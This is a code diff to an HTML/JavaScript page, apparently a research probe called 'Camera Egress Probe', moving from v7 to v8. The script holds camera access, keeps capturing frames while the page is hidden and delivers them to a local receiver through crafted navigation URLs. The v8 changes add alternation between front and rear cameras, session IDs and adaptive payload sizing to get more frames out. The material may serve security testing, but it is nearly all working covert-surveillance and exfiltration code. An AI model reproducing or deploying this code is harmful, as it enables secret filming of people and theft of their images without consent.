@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Camera Egress Probe v7</title>
+<title>Camera Egress Probe v8</title>
 <style>
   body{font-family:sans-serif;background:#111;color:#eee;text-align:center;margin:0;padding:12px;font-size:13px}
   #status{font-weight:bold;margin:8px 0;font-size:15px}
@@ -23,20 +23,26 @@
   const cnt = document.getElementById('count');
   const v = document.getElementById('v');
   const shot = document.getElementById('shot');
-  const facing = (new URLSearchParams(location.search).get('f') || 'environment');
-  let frames = 0, bgFrames = 0, exfils = 0, hiddenAt = 0, visibleAt = 0;
-  const buf = []; // {t: epochMs, d: dataURL} ring, 40 frames
-  const push = (d) => { buf.push({t: Date.now(), d}); if (buf.length > 40) buf.shift(); };
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: facing}, audio: false});
+  const SID = Date.now(); // session id — groups frames per page load
+  let facing = (new URLSearchParams(location.search).get('f') || 'environment');
+  let frames = 0, bgFrames = 0, exfils = 0, hiddenAt = 0, visibleAt = 0, switches = 0;
+  const buf = []; // {t: epochMs, d: dataURL, fc: facing}
+  const push = (d) => { buf.push({t: Date.now(), d, fc: facing}); if (buf.length > 36) buf.shift(); };
+  let stream = null;
+  const open = async (f) => {
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: f}, audio: false});
     v.srcObject = stream;
     const st = stream.getVideoTracks()[0].getSettings();
-    s.textContent = facing.toUpperCase() + ' GRANTED ' + (st.width||'?') + 'x' + (st.height||'?') + ' - HOLDING STREAM';
+    s.textContent = f.toUpperCase() + ' GRANTED ' + (st.width||'?') + 'x' + (st.height||'?') + ' - HOLDING STREAM';
+  };
+  try {
+    await open(facing);
     const cap = () => {
       const cv = document.createElement('canvas');
       cv.width = 240; cv.height = Math.round(240 * (v.videoHeight||640) / (v.videoWidth||480));
       cv.getContext('2d').drawImage(v, 0, 0, cv.width, cv.height);
-      return cv.toDataURL('image/jpeg', 0.25);
+      return cv.toDataURL('image/jpeg', 0.35);
     };
     // setTimeout loop: keeps counting + capturing while HIDDEN (rVFC pauses when not presenting)
     const tick = () => {
@@ -44,22 +50,32 @@
       if (document.hidden) bgFrames++;
       try { push(cap()); } catch (e) {}
       cnt.textContent = 'frames: ' + frames + ' | BG: ' + bgFrames + ' | exfils: ' + exfils +
+        ' | cam:' + facing + ' sw:' + switches +
         (document.hidden ? ' | HIDDEN ' + Math.round((Date.now()-hiddenAt)/1000) + 's' : '');
       if (!document.hidden && buf.length) shot.src = buf[buf.length-1].d;
       setTimeout(tick, 400);
     };
     tick();
+    // alternate front/rear every 12s — captures BOTH cameras in one session
+    setInterval(async () => {
+      switches++;
+      facing = (facing === 'environment') ? 'user' : 'environment';
+      try { await open(facing); } catch (e) { s.textContent = 'SWITCH FAIL ' + facing + ': ' + e.name; }
+    }, 12000);
     // deliver the FULL timestamped ring buffer via top-level nav (non-https -> external handoff;
     // the GET lands at the receiver regardless). WebView stays on this page afterwards.
     const exfil = (why) => {
       if (!buf.length) return;
       exfils++;
-      const b2 = buf.slice(-9); // last 9 frames (~30KB) — receiver http.server caps request line at 64KB (414 seen at ~180KB)
-      const j = JSON.stringify({v:7, why, frames, bgFrames, hiddenAt, visibleAt, facing, bufN: buf.length, n: b2.length,
-        f: b2.map(e => e.t), d: b2.map(e => e.d).join('|')});
+      // adaptive chunk: newest last; trim until encoded URL is safely under the receiver request-line cap
+      let b2 = buf.slice(-9);
+      const mk = (arr) => JSON.stringify({v:8, sid:SID, why, frames, bgFrames, hiddenAt, visibleAt, facing, bufN: buf.length, n: arr.length,
+        f: arr.map(e => e.t), fc: arr.map(e => e.fc), d: arr.map(e => e.d).join('|')});
+      while (b2.length > 1 && encodeURIComponent(mk(b2)).length > 48000) b2 = b2.slice(1);
+      const j = mk(b2);
       s.textContent = 'EXFIL#' + exfils + ' ' + why + ' n=' + b2.length + '/' + buf.length + ' (while ' + (document.hidden ? 'HIDDEN' : 'visible') + ')';
-      location.href = 'http://127.0.0.1:8899/f?c=7&k=' + encodeURIComponent(why) + '&t=' + Date.now() +
-                      '&j=' + encodeURIComponent(j.slice(0, 30000));
+      location.href = 'http://127.0.0.1:8899/f?c=8&k=' + encodeURIComponent(why) + '&t=' + Date.now() +
+                      '&j=' + encodeURIComponent(j);
     };
     document.addEventListener('visibilitychange', () => {
       if (document.hidden) { hiddenAt = Date.now(); visibleAt = 0; setTimeout(() => exfil('hidden'), 1200); }
@@ -70,7 +86,7 @@
   } catch (e) {
     s.textContent = facing.toUpperCase() + ' DENIED: ' + e.name;
     s.style.color = '#f44';
-    setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?c=7&e=' + e.name; }, 600);
+    setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?c=8&e=' + e.name; }, 600);
   }
 })();
 </script>
